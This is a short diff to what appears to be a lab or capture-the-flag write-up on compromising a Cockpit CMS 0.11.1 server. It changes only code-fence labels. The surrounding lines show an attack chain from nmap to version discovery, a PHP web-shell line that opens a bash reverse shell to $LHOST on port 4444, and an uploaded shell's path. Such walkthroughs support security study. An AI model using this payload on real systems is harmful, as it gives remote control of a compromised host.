@@ -34,7 +34,7 @@ The observations in this case inform a review of evidence and artifact review an
 
 ## Attack Chain Overview
 
-```
+```text
 nmap -> 22, 80 (Apache 2.4.18)
     |
 curl /package.json -> "version": "0.11.1" (Cockpit CMS, vulnerable)
@@ -130,7 +130,7 @@ system('bash -c "bash -i >& /dev/tcp/$LHOST/4444 0>&1"');
 The recorded payload is stored as [php-bash-reverse-shell-cmspit.php](../../../scripts/web-shells/php-bash-reverse-shell-cmspit.php).
 
 The "Direct link" reveals the on-disk path:
-```
+```text
 http://$TARGET/storage/uploads/2026/04/29/69f24f45d48fbshell.php
 ```
 
